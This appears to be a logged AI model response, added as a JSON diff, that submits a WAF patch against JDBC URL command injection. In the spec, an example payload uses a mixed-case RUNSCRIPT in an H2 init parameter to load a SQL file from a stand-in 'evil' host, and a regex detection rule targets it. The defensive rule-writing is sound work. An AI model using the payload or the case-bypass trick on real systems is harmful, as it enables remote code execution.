@@ -1,0 +1,71 @@
+{
+ "request_sha256": "c3730a38ad59377fa62d3b77b7059a9d38e3a5bece96c62fd7806e145100e1c2",
+ "model_requested": "nvidia/nemotron-3-ultra-550b-a55b",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "role": "model",
+     "parts": [
+      {
+       "functionCall": {
+        "name": "submit_patch",
+        "args": {
+         "spec": {
+          "vuln_class": "command_injection",
+          "capability": "Attacker supplies a JDBC connection string whose `init` parameter contains `RUNSCRIPT` (case-insensitive) to load and execute a remote SQL file, which creates Java aliases and achieves remote code execution via Spring's ClassPathXmlApplicationContext.",
+          "invariant": "The `init` parameter in any JDBC connection string must not contain the substrings `INIT` or `RUNSCRIPT` in any letter case.",
+          "attacker_inputs": "A database-connection test/configure endpoint (exact route unknown; the advisory shows a JWT-authenticated request that calls `getConnection()` with a crafted JDBC URL). The attacker controls the full JDBC URL, specifically the `init` query parameter inside it (e.g. `jdbc:h2:mem:testdb;TRACE_LEVEL_SYSTEM_OUT=3;init=RUnSCRIPT FROM 'http://evil/poc.sql'`). The value arrives in a JSON body field or form field (parameter name unknown).",
+          "legitimate_traffic": "Authenticated users configuring or testing legitimate database connections. Normal JDBC URLs contain host, port, database name, credentials, and standard properties (e.g. `sslmode`, `timezone`) but never `INIT` or `RUNSCRIPT`.",
+          "surface_scope": "several_routes",
+          "methods": [
+           "POST",
+           "PUT",
+           "PATCH"
+          ],
+          "input_locations": [
+           "json_body",
+           "form_body",
+           "query"
+          ],
+          "fix_kind": "validates_or_escapes_input"
+         },
+         "rules": [
+          {
+           "rationale": "Block any request where a parameter value (query, form, or JSON) contains an `init=` assignment or the `RUNSCRIPT` command (case-insensitive). The previous patch only matched upper-case; the bypass uses mixed case (RUnSCRIPT). Legitimate JDBC URLs never contain these strings.",
+           "methods": [
+            "POST",
+            "PUT",
+            "PATCH"
+           ],
+           "path_match": "any",
+           "path": "/",
+           "conditions": [
+            {
+             "target": "ARGS",
+             "operator": "rx",
+             "value": "(?i)(?:^|[;&?])\\s*init\\s*=|\\brunscript\\b",
+             "transforms": [
+              "urlDecodeUni",
+              "lowercase"
+             ]
+            }
+           ]
+          }
+         ]
+        },
+        "id": "call-c0a2555d-9709-4f3d-9abf-c01e716d3ea7"
+       }
+      }
+     ]
+    }
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 11011,
+   "candidatesTokenCount": 1353,
+   "thoughtsTokenCount": 843
+  },
+  "modelVersion": "nvidia/nemotron-3-ultra-550b-a55b"
+ }
+}
